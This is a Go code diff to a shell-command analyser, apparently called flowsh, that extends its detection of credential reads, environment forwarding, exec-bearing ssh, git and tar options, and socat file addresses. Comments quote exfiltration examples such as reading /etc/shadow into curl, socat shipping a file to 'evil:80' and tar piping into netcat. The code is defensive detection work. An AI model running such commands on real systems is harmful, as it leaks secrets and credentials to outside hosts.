@@ -4,6 +4,7 @@ import (
 	"strings"
 
 	"github.com/v0lka/flowsh/engine"
+	"github.com/v0lka/flowsh/front/bash"
 	"github.com/v0lka/flowsh/kb"
 )
 
@@ -143,8 +144,12 @@ func splitSedCommands(script string) []string {
 		case c == ';' || c == '\n':
 			flush()
 		case c == '{' || c == '}':
+			// A block brace is a command separator in sed's grammar: the
+			// commands inside `{ … }` are parsed as if written on their own
+			// lines, so flushing the brace lets a following `w`/`e`/`r` start
+			// a new command piece (Finding 19).
 			b.WriteByte(c)
-			atCmd = true
+			flush()
 		default:
 			b.WriteByte(c)
 			if atCmd && !isSedAddrChar(c) {
@@ -299,32 +304,66 @@ func stripSedAddress(s string) string {
 // sshExecDirectives are the ssh_config directives whose value is a shell command
 // line ssh runs locally (or, for RemoteCommand, on the server). `man ssh_config`
 // documents ProxyCommand and LocalCommand as "executed with the user's shell".
+// PKCS11Provider and SecurityKeyProvider name a shared object the client
+// dlopen()s into its own process (Finding 101): attacker-chosen code runs with
+// the client's privileges, so they are code-execution sinks exactly like
+// ProxyCommand.
 var sshExecDirectives = map[string]bool{
-	"proxycommand":       true,
-	"localcommand":       true,
-	"knownhostscommand":  true,
-	"permitlocalcommand": true,
+	"proxycommand":        true,
+	"localcommand":        true,
+	"knownhostscommand":   true,
+	"permitlocalcommand":  true,
+	"pkcs11provider":      true,
+	"securitykeyprovider": true,
+}
+
+// sshCredDirectives are the ssh_config directives whose value names the
+// client's own authentication material: the private key IdentityFile reads,
+// the certificate CertificateFile reads, and the agent socket IdentityAgent
+// connects to. `-o IdentityFile=KEY` is the documented equivalent of `-i KEY`
+// (ssh_config(5)), so it is the credential access `-i` reports (Finding 157).
+var sshCredDirectives = map[string]bool{
+	"identityfile":    true,
+	"certificatefile": true,
+	"identityagent":   true,
+}
+
+// sshEnvDirectives are the ssh_config directives that forward the local
+// environment to the server: SendEnv=NAME (sent when the server's AcceptEnv
+// admits it) and SetEnv=NAME (without `=VALUE` the local value is sent). The
+// variables named are read from the environment and leave with the connection
+// (Finding 123).
+var sshEnvDirectives = map[string]bool{
+	"sendenv": true,
+	"setenv":  true,
+}
+
+// splitSSHDirective splits an `-o` directive value into its lower-cased name
+// and value. OpenSSH's own reader (misc.c WHITESPACE " \t\r\n", readconf.c
+// strdelim) treats '=' and every whitespace character as the name/value
+// delimiter, so `ProxyCommand<TAB>cmd`, `ProxyCommand\ncmd` and `ProxyCommand
+// cmd` all carry the command; splitting on '=' and a single space only missed
+// the tab/newline spellings (Finding 101).
+func splitSSHDirective(v string) (name, val string) {
+	v = strings.TrimSpace(v)
+	if v == "" {
+		return "", ""
+	}
+	if i := strings.IndexAny(v, "= \t\r\n"); i >= 0 {
+		return strings.ToLower(strings.TrimSpace(v[:i])), strings.TrimSpace(v[i+1:])
+	}
+	return strings.ToLower(v), ""
 }
 
 // sshDirectiveExec reports the command line an `-o NAME=VALUE` directive runs.
-// It accepts both the `NAME=VALUE` and the space-joined `NAME VALUE` spellings.
-// The boolean is false when the directive is not exec-bearing (or, for
-// PermitLocalCommand, when the directive merely enables a command named
+// It accepts both the `NAME=VALUE` and the whitespace-joined `NAME VALUE`
+// spellings. The boolean is false when the directive is not exec-bearing (or,
+// for PermitLocalCommand, when the directive merely enables a command named
 // elsewhere — it still denotes an exec-capable configuration, so it is treated
 // as one).
 func sshDirectiveExec(v string) (string, bool) {
-	v = strings.TrimSpace(v)
-	if v == "" {
-		return "", false
-	}
-	name, val := v, ""
-	if i := strings.IndexByte(v, '='); i >= 0 {
-		name, val = v[:i], strings.TrimSpace(v[i+1:])
-	} else if i := strings.IndexByte(v, ' '); i >= 0 {
-		name, val = v[:i], strings.TrimSpace(v[i+1:])
-	}
-	name = strings.ToLower(strings.TrimSpace(name))
-	if !sshExecDirectives[name] {
+	name, val := splitSSHDirective(v)
+	if name == "" || !sshExecDirectives[name] {
 		return "", false
 	}
 	// Every directive except PermitLocalCommand *is* a command line: an empty
@@ -341,6 +380,45 @@ func sshDirectiveExec(v string) (string, bool) {
 		return "", false
 	}
 	return val, true
+}
+
+// sshDirectiveCred reports the credential target an `-o` directive names
+// (Finding 157): the file (or agent socket) the client authenticates with.
+// ssh_config's `none` disables the directive and names no file.
+func sshDirectiveCred(v string) (string, bool) {
+	name, val := splitSSHDirective(v)
+	if name == "" || !sshCredDirectives[name] {
+		return "", false
+	}
+	switch strings.ToLower(val) {
+	case "", "none":
+		return "", false
+	}
+	return val, true
+}
+
+// sshDirectiveEnv reports the environment variable names an `-o SendEnv=` /
+// `-o SetEnv=` directive forwards to the server (Finding 123). A SetEnv
+// spelling that carries its own `NAME=VALUE` sends a literal and reads
+// nothing, so it names no variable; a pattern (`LC_*`) names a set the
+// analysis cannot enumerate and is reported as the unknown name "".
+func sshDirectiveEnv(v string) ([]string, bool) {
+	name, val := splitSSHDirective(v)
+	if name == "" || !sshEnvDirectives[name] || val == "" {
+		return nil, false
+	}
+	if name == "setenv" && strings.Contains(val, "=") {
+		return nil, false
+	}
+	var names []string
+	for _, n := range strings.Fields(val) {
+		if strings.ContainsAny(n, "*?[") {
+			names = append(names, "")
+			continue
+		}
+		names = append(names, strings.TrimPrefix(n, "$"))
+	}
+	return names, true
 }
 
 // ---------------------------------------------------------------------------
@@ -436,8 +514,20 @@ var nameLtFileSpecs = map[string]bool{
 // understands every documented curl spelling — `@path`, `@-`, `name=@path`,
 // `name@path` and `name=<path` — and returns the path so the caller's existing
 // FSRead / taint / pairing logic applies unchanged.
+//
+// A value the analysis cannot see but whose provenance is already secret is a
+// payload reference as well: the secret read that produced it is in the report
+// (`set -- "$(cat /etc/shadow)"; curl -d "$1"`, `curl -d "$SECRET"`). Binding
+// it as a destination widened the target to ⊤ and, through the Finding 1
+// escalation, added a CodeExec[⊤] that turned the documented exfiltration pair
+// into a conservative report (Findings 89/116). The payload keeps its
+// provenance on a bottom target — the value is data, not an address — and the
+// egress pairs with the secret read exactly as the `@file` spelling does.
 func fileRefPathFor(spec string, value Arg) (path string, fromStdin, ok bool) {
 	if !value.Literal || value.Value == "" {
+		if value.Taint.Contains(engine.TaintSecret) {
+			return "", false, true
+		}
 		return "", false, false
 	}
 	return fileRefPathString(spec, value.Value)
@@ -563,6 +653,19 @@ var languageFileSpecs = map[string]map[string]bool{
 	"sqlite3":   {"-init": true},
 	"gdb":       {"-x": true, "--command": true},
 	"redis-cli": {"--eval": true},
+	// Deferred shell execution (Finding 8): at/batch `-f FILE` and crontab's
+	// FILE positional install a file of commands the scheduler later runs
+	// through /bin/sh, and `crontab -e` edits that file. The analysis cannot
+	// read it, so the invocation widens to ⊤ exactly like the stdin spelling.
+	"at":      {"-f": true, "--file": true},
+	"batch":   {"-f": true, "--file": true},
+	"crontab": {"FILE": true, "-e": true},
+	// sftp's `-b FILE`/`--batch FILE` is a file of sftp commands — `put
+	// SECRET`, and `!cmd` which runs a local shell command through system(3)
+	// (sftp(1)). The analysis cannot read it, so the invocation widens to ⊤
+	// exactly like the stdin spelling `-b -`, which the frontend already
+	// degrades (Finding 103). The file's read is reported beside the ⊤.
+	"sftp": {"-b": true, "--batch": true},
 }
 
 // isLanguageFile reports whether (command, spec) names a file of the command's
@@ -572,6 +675,44 @@ func isLanguageFile(cmd *kb.Command, spec string) bool {
 		return false
 	}
 	return languageFileSpecs[cmd.Name][spec]
+}
+
+// ---------------------------------------------------------------------------
+// Finding 112: history's / fc's optional FILENAME operand
+// ---------------------------------------------------------------------------
+
+// historyFileSpecs are the history-file options of bash's history and fc
+// builtins. Each takes an optional FILENAME operand; without one bash uses
+// HISTFILE, so the binder resolves that variable from the invocation's
+// environment (historyDefaultFile) instead of reporting an unbound target.
+var historyFileSpecs = map[string]map[string]bool{
+	"history": {"-r": true, "-n": true, "-w": true, "-a": true},
+	"fc":      {"-R": true, "-W": true, "-A": true},
+}
+
+// isHistoryFileSpec reports whether (command, spec) is one of the
+// history-file options of Finding 112.
+func isHistoryFileSpec(cmd *kb.Command, spec string) bool {
+	if cmd == nil {
+		return false
+	}
+	return historyFileSpecs[cmd.Name][spec]
+}
+
+// historyDefaultFile resolves HISTFILE from the invocation's environment
+// assignments (the last assignment wins, as in the shell): a literal value
+// names the file history writes or reads when no operand is given. A dynamic
+// or absent HISTFILE reports false, and the effect stays ⊤.
+func historyDefaultFile(cmd *kb.Command, env []EnvAssign) (string, bool) {
+	if cmd == nil || (cmd.Name != "history" && cmd.Name != "fc") {
+		return "", false
+	}
+	for i := len(env) - 1; i >= 0; i-- {
+		if env[i].Name == "HISTFILE" && env[i].Value.Literal && env[i].Value.Value != "" {
+			return env[i].Value.Value, true
+		}
+	}
+	return "", false
 }
 
 // ---------------------------------------------------------------------------
@@ -876,6 +1017,11 @@ func isInstallCommand(cmd *kb.Command) bool {
 	return cmd != nil && cmd.Name == "install"
 }
 
+// isSevenZip reports whether cmd is one of the 7-Zip rows (7z, 7za).
+func isSevenZip(cmd *kb.Command) bool {
+	return cmd != nil && (cmd.Name == "7z" || cmd.Name == "7za")
+}
+
 // isPatchCommand reports whether cmd is patch's row.
 func isPatchCommand(cmd *kb.Command) bool {
 	return cmd != nil && cmd.Name == "patch"
@@ -914,24 +1060,216 @@ func execTextEffect(text string, a Arg) engine.Effect {
 	}
 }
 
-// splitAddressGroup partitions a netcat-dialect egress operand group into the
-// operands that name a destination and the operands that run a program
-// (socat's EXEC:/SYSTEM: address types, Finding 25). Any non-netcat parameter
-// group is returned unchanged.
-func splitAddressGroup(cmd *kb.Command, p kb.Param, group []Arg) (egress, execs []Arg) {
+// credFileEffect builds the CredAccess for a credential file an option names
+// (ssh -o IdentityFile=KEY, Finding 157): the same effect `-i KEY` reports —
+// the client reads the key to authenticate. An unbound name widens to ⊤.
+func credFileEffect(target string) engine.Effect {
+	t := engine.ScopeTop()
+	if target != "" {
+		t = engine.ScopeOf(target)
+	}
+	return engine.Effect{
+		Kind:       engine.KindCredAccess,
+		Target:     t,
+		Mode:       engine.ModeDirect,
+		Certainty:  engine.CertaintyCertain,
+		Taint:      engine.TaintBottom(),
+		Reversible: true,
+	}
+}
+
+// envReadEffect builds the EnvRead of one variable an option forwards to the
+// peer (ssh -o SendEnv=NAME, Finding 123). An empty name is the unknown-
+// variable read (a `*`/`LC_*` pattern): over ⊤, so it is secret-bearing by
+// construction like a bare printenv.
+func envReadEffect(name string) engine.Effect {
+	t := engine.ScopeTop()
+	if name != "" {
+		t = engine.ScopeOf(name)
+	}
+	return engine.Effect{
+		Kind:       engine.KindEnvRead,
+		Target:     t,
+		Mode:       engine.ModeDirect,
+		Certainty:  engine.CertaintyCertain,
+		Taint:      engine.TaintBottom(),
+		Reversible: true,
+	}
+}
+
+// fileAddressPrefixes are the socat address types that name a local file:
+// FILE:<path> opens it with fopen semantics, OPEN:<path> with open(). The
+// file is read (or written) locally; it is not a network destination, and
+// lowering it as one let the host grammar drop it, so a staged copy shipped
+// through `socat -u FILE:/tmp/x TCP:evil:80` reported no read and formed no
+// exfiltration pair (Finding 120).
+var fileAddressPrefixes = []string{"file:", "open:"}
+
+// fileAddress reports whether an address operand names a local file, and the
+// path it names without the address-type prefix.
+func fileAddress(v string) (string, bool) {
+	for _, p := range fileAddressPrefixes {
+		if len(v) > len(p) && strings.EqualFold(v[:len(p)], p) {
+			return v[len(p):], true
+		}
+	}
+	return "", false
+}
+
+// bareFilePath reports whether a netcat-dialect operand is a local file path
+// rather than an address: socat accepts a bare path as the file address
+// (`socat -u /tmp/x TCP:evil:80` is FILE:/tmp/x), and such an operand names
+// no host, so the egress gate dropped it silently (Finding 120).
+func bareFilePath(v string) bool {
+	return strings.HasPrefix(v, "/") || strings.HasPrefix(v, "./") ||
+		strings.HasPrefix(v, "../") || strings.HasPrefix(v, "~/")
+}
+
+// localAddressPrefixes are socat address types that name a local, non-network
+// resource (a Unix socket, a pipe, a pty, a file descriptor). They are neither
+// a destination nor an exec sink, and an operand of one of these types is not
+// an unknown address either — it is left out of the report rather than
+// reported as ⊤ egress.
+var localAddressPrefixes = map[string]bool{
+	"unix-connect:": true, "unix-listen:": true, "unix-client:": true,
+	"unix-recvfrom:": true, "unix-recv:": true, "unix-sendto:": true,
+	"unix-datagram:": true, "abstract-connect:": true, "abstract-listen:": true,
+	"abstract-recvfrom:": true, "abstract-recv:": true, "abstract-sendto:": true,
+	"abstract-datagram:": true, "pipe:": true, "pty:": true, "tun:": true,
+	"tap:": true, "fd:": true, "stdio:": true, "exec:": true, "system:": true,
+	"file:": true, "open:": true, "create:": true, "gopen:": true, "readline:": true,
+	"socket-listen:": true, "gen:": true, "interface:": true, "ip4-recv:": true,
+	"ip6-recv:": true, "ip-recv:": true, "ip4-recvfrom:": true, "ip6-recvfrom:": true,
+	"ip-recvfrom:": true, "udp-recvfrom:": true, "udp4-recvfrom:": true,
+	"udp6-recvfrom:": true, "udp-recv:": true, "rawip-recv:": true,
+}
+
+// unknownAddressType reports whether v is a socat address of an unrecognised
+// TYPE: — a type name in socat's canonical upper-case spelling (letters,
+// digits and hyphens) that is neither an exec, file, local nor egress type.
+// socat documents dozens of address families; a new or unmodelled one must
+// not turn into "no network effect" (Finding 111b). The lower-case spelling
+// is deliberately not matched: `evil:4444` is a host and port.
+func unknownAddressType(v string) bool {
+	i := strings.IndexByte(v, ':')
+	if i <= 0 {
+		return false
+	}
+	typ := strings.ToLower(v[:i])
+	for c := 0; c < i; c++ {
+		ch := v[c]
+		if (ch < 'A' || ch > 'Z') && (ch < '0' || ch > '9') && ch != '-' {
+			return false
+		}
+	}
+	if _, ok := execAddress(v); ok {
+		return false
+	}
+	if _, ok := fileAddress(v); ok {
+		return false
+	}
+	if localAddressPrefixes[typ+":"] {
+		return false
+	}
+	return !engine.EgressProtocolPrefix(typ + ":")
+}
+
+// addressGroup is the partition of a netcat-dialect operand group by what
+// each address does (Findings 25, 111b, 120): egress names a destination,
+// execs run a program, files read a local file, and unresolved names a
+// network address whose type the analysis does not model (reported as ⊤
+// egress rather than dropped).
+type addressGroup struct {
+	egress     []Arg
+	execs      []Arg
+	files      []Arg
+	unresolved []Arg
+}
+
+// splitAddressGroup partitions a netcat-dialect egress operand group into
+// its address kinds. Any non-netcat parameter group is returned unchanged as
+// egress.
+func splitAddressGroup(cmd *kb.Command, p kb.Param, group []Arg) addressGroup {
+	var g addressGroup
 	if cmd == nil || cmd.Dialect != kb.DialectNetcat || p.Effect.Kind != engine.KindNetEgress || len(group) == 0 {
-		return group, nil
+		g.egress = group
+		return g
 	}
 	for _, a := range group {
 		if a.Literal {
 			if _, ok := execAddress(a.Value); ok {
-				execs = append(execs, a)
+				g.execs = append(g.execs, a)
+				continue
+			}
+			if path, ok := fileAddress(a.Value); ok {
+				if path != "" {
+					g.files = append(g.files, Arg{Value: path, Literal: true, Pos: a.Pos})
+				}
+				continue
+			}
+			if bareFilePath(a.Value) {
+				g.files = append(g.files, a)
+				continue
+			}
+			if unknownAddressType(a.Value) {
+				g.unresolved = append(g.unresolved, a)
 				continue
 			}
 		}
-		egress = append(egress, a)
+		g.egress = append(g.egress, a)
 	}
-	return egress, execs
+	return g
+}
+
+// addressFileEffects lowers the file addresses of a netcat client to the
+// reads they perform (Finding 120): the path is reported without the
+// FILE:/OPEN: prefix so the secret-staging map and SecretPath both apply.
+func addressFileEffects(files []Arg) []engine.Effect {
+	out := make([]engine.Effect, 0, len(files))
+	for _, a := range files {
+		e, _ := uploadSourceRead(a, nil)
+		out = append(out, e)
+	}
+	return out
+}
+
+// addressFileDerivations justifies the reads of addressFileEffects.
+func addressFileDerivations(files []Arg, cmdAtom engine.Atom) []engine.Derivation {
+	out := make([]engine.Derivation, 0, len(files))
+	for _, a := range files {
+		e := addressFileEffects([]Arg{a})[0]
+		out = append(out, derive(e, []engine.Atom{cmdAtom, operandAtom(a.Value, a.Pos)}, "fs.read"))
+	}
+	return out
+}
+
+// addressUnresolvedEffects reports the addresses whose type the analysis
+// does not model as unresolved egress (⊤), so an unrecognised socat address
+// family never turns into "no network effect" (Finding 111b).
+func addressUnresolvedEffects(unresolved []Arg) []engine.Effect {
+	out := make([]engine.Effect, 0, len(unresolved))
+	for range unresolved {
+		out = append(out, engine.Effect{
+			Kind:       engine.KindNetEgress,
+			Target:     engine.ScopeTop(),
+			Mode:       engine.ModeDirect,
+			Certainty:  engine.CertaintyCertain,
+			Taint:      engine.TaintBottom(),
+			Reversible: true,
+		})
+	}
+	return out
+}
+
+// addressUnresolvedDerivations justifies the unresolved egress of
+// addressUnresolvedEffects.
+func addressUnresolvedDerivations(unresolved []Arg, cmdAtom engine.Atom) []engine.Derivation {
+	out := make([]engine.Derivation, 0, len(unresolved))
+	for _, a := range unresolved {
+		e := addressUnresolvedEffects([]Arg{a})[0]
+		out = append(out, derive(e, []engine.Atom{cmdAtom, operandAtom(a.Value, a.Pos)}, "net.egress"))
+	}
+	return out
 }
 
 // addressExecEffects lowers the EXEC:/SYSTEM: address operands of a netcat
@@ -1441,6 +1779,17 @@ func gitConfigExecKey(cmd *kb.Command, spec string, value Arg) (string, bool) {
 // execBearingConfigKey is the key vocabulary of gitConfigExecKey. Keys are
 // case-insensitive, and the section/name wildcards are matched structurally so
 // `alias.x`, `diff.mydriver.command` and `filter.lfs.clean` all qualify.
+//
+// Finding 68: the list is the whole family git documents as "a program to run",
+// not only the core.* keys. Each of these runs the value as a program (or a
+// shell command line) at some point of the operation it configures:
+// credential.helper (git-credentials(7): "may also be an absolute path with
+// arguments or, if preceded by !, shell commands", and credential.<url>.helper
+// scopes it), core.askPass ("an external program"), gpg.program, sequencer.editor,
+// core.gitProxy ("a proxy command to execute"), mergetool.<tool>.cmd ("evaluated
+// in shell"), tar.<format>.command, diff.external ("using the given command"),
+// filter.<driver>.process, browser.<tool>.path, sendemail.sendmailcmd and the
+// instaweb.* program selection.
 func execBearingConfigKey(k string) bool {
 	if strings.HasPrefix(k, "alias.") && len(k) > len("alias.") {
 		return true
@@ -1448,15 +1797,161 @@ func execBearingConfigKey(k string) bool {
 	if strings.HasPrefix(k, "diff.") && (strings.HasSuffix(k, ".command") || strings.HasSuffix(k, ".textconv")) {
 		return true
 	}
-	if strings.HasPrefix(k, "filter.") && (strings.HasSuffix(k, ".clean") || strings.HasSuffix(k, ".smudge")) {
+	if strings.HasPrefix(k, "filter.") && (strings.HasSuffix(k, ".clean") || strings.HasSuffix(k, ".smudge") || strings.HasSuffix(k, ".process")) {
+		return true
+	}
+	if strings.HasPrefix(k, "credential.") && strings.HasSuffix(k, ".helper") {
+		return true
+	}
+	if strings.HasPrefix(k, "mergetool.") && strings.HasSuffix(k, ".cmd") {
+		return true
+	}
+	if strings.HasPrefix(k, "tar.") && strings.HasSuffix(k, ".command") {
+		return true
+	}
+	if strings.HasPrefix(k, "browser.") && strings.HasSuffix(k, ".path") {
+		return true
+	}
+	if strings.HasPrefix(k, "instaweb.") {
 		return true
 	}
 	switch k {
 	case "core.pager", "core.sshcommand", "core.editor", "core.fsmonitor",
-		"core.hookspath", "include.path":
+		"core.hookspath", "include.path",
+		"credential.helper", "core.askpass", "gpg.program", "sequencer.editor",
+		"core.gitproxy", "diff.external", "web.browser", "sendemail.sendmailcmd":
 		return true
 	}
 	return false
+}
+
+// wrapperOwnEffects binds a peeled wrapper's own knowledge-base effects from
+// its recorded option words (Finding 113). The frontend peels `xargs -a FILE`
+// as a wrapper and hands the binder only the payload command, so the row's own
+// `-a → FSRead` was never lowered: the file xargs read was reported nowhere,
+// and the payload's tainted egress formed no exfiltration pair. Only the
+// wrapper's filesystem and credential effects are bound here — its privilege
+// effect is wrapperElevation's decision, its environment writes are
+// envAssignEffects', and the process it spawns is the payload's.
+func (b *Binder) wrapperOwnEffects(kw *kb.Command, w Wrapper, stdinTaint engine.Taint, file string) ([]engine.Effect, []engine.Derivation) {
+	// The normalized wrapper records its option words without individual
+	// positions; the wrapper's own name word is the closest located token, so
+	// every option atom cites it (the why-trace requires a located atom).
+	opts := make([]Arg, len(w.Options))
+	for i, o := range w.Options {
+		o.Pos = w.Pos
+		opts[i] = o
+	}
+	_, matches, _, degrade := parseArgs(kw, opts)
+	var out []engine.Effect
+	var ders []engine.Derivation
+	cmdAtom := commandAtom(kw.Name, withFile(w.Pos, file))
+	for _, m := range matches {
+		switch m.param.Effect.Kind {
+		case engine.KindFSRead, engine.KindFSWrite, engine.KindCredAccess:
+		default:
+			continue
+		}
+		mv := m.value
+		mv.Pos = withFile(mv.Pos, file)
+		atoms := []engine.Atom{cmdAtom, flagAtom(m.param.Spec, withFile(m.pos, file))}
+		if m.hasVal && mv.Value != "" {
+			atoms = append(atoms, operandAtom(mv.Value, mv.Pos))
+		}
+		effs, ds := lowerParam(kw, m.param, mv, engine.ScopeBottom(), engine.TaintBottom(), stdinTaint, atoms, false, "")
+		out = append(out, effs...)
+		ders = append(ders, ds...)
+	}
+	if degrade {
+		te := topEffect(engine.ModeDirect)
+		out = append(out, te)
+		ders = append(ders, derive(te, []engine.Atom{cmdAtom}, "code.exec"))
+	}
+	return out, ders
+}
+
+// gitConfigEnvExecKey reports whether a git `--config-env=KEY=ENVVAR` option
+// names an exec-bearing key (Finding 68): the value is read from the
+// environment at run time, so the command that runs is not on the command
+// line — the execution is certain and its subject is ⊤, not the KEY=ENVVAR
+// text.
+func gitConfigEnvExecKey(cmd *kb.Command, spec string, value Arg) bool {
+	if cmd == nil || cmd.Name != "git" || spec != "--config-env" || !value.Literal {
+		return false
+	}
+	key, _, ok := strings.Cut(value.Value, "=")
+	return ok && execBearingConfigKey(strings.ToLower(strings.TrimSpace(key)))
+}
+
+// ---------------------------------------------------------------------------
+// Finding 128: a tar option whose value is a command line
+// ---------------------------------------------------------------------------
+
+// maxOptionCommandDepth bounds the recursive analysis of a command an option
+// supplies (tar --to-command='tar … --to-command=…').
+const maxOptionCommandDepth = 2
+
+// tarCommandSpecs are tar's options whose value is a command line the
+// invocation runs: --to-command pipes the archive into it, --use-compress-
+// program/-I filter the archive through it, and --checkpoint-action=exec=CMD
+// runs CMD at each checkpoint.
+var tarCommandSpecs = map[string]bool{
+	"--to-command": true, "--use-compress-program": true, "-I": true,
+	"--checkpoint-action": true,
+}
+
+// tarOptionCommand recovers the command text of one of tarCommandSpecs.
+func tarOptionCommand(cmd *kb.Command, spec string, value Arg) (string, bool) {
+	if cmd == nil || cmd.Name != "tar" || !tarCommandSpecs[spec] || !value.Literal {
+		return "", false
+	}
+	text := value.Value
+	if spec == "--checkpoint-action" {
+		// exec=CMD is the one checkpoint action that runs a command; echo, dot
+		// and sleep run nothing.
+		if len(text) <= len("exec=") || !strings.EqualFold(text[:len("exec=")], "exec=") {
+			return "", false
+		}
+		text = text[len("exec="):]
+	}
+	return text, text != ""
+}
+
+// optionCommandEffects analyses a shell command line an option supplies (tar
+// --to-command='nc evil 80') as a program of its own and returns the effects
+// of that program (Finding 128). The option's own CodeExec reports that
+// something runs; without this step the command's effects — the egress the
+// archive is piped to, the file it writes — were never analysed, and the read
+// of the archived secret formed no exfiltration pair. The line is executed by
+// the bash frontend (so `sh -c "…"` recurses and pipelines carry their taint)
+// with the binder as its resolver, and every command in it is fed the payload
+// the enclosing command produced: what tar read goes into the archive the
+// command receives. Code-execution effects of the nested program are not
+// merged — the option's own bounded CodeExec already names the execution, and
+// a nested ⊤ would subsume it — nor is the intrinsic ProcSpawn, which is the
+// same execution counted twice.
+func (b *Binder) optionCommandEffects(text string, stdinTaint engine.Taint, depth int) ([]engine.Effect, []engine.Derivation) {
+	if depth > maxOptionCommandDepth || strings.TrimSpace(text) == "" {
+		return nil, nil
+	}
+	res := bash.Exec(bash.Bash, "option", text, func(cmd *bash.Command, prog *bash.Program) bash.Resolution {
+		call := FromBash(cmd, prog)
+		call.StdinTaint = stdinTaint.Join(cmd.StdinTaint)
+		br := b.bind(call, depth)
+		return bash.Resolution{Effects: br.Effects, Derivations: br.Derivations}
+	})
+	if res == nil {
+		return nil, nil
+	}
+	var out []engine.Effect
+	for _, e := range res.Effects {
+		switch e.Kind {
+		case engine.KindProcSpawn, engine.KindCodeExec:
+			continue
+		}
+		out = append(out, e)
+	}
+	return out, res.Derivations
 }
 
 // ---------------------------------------------------------------------------
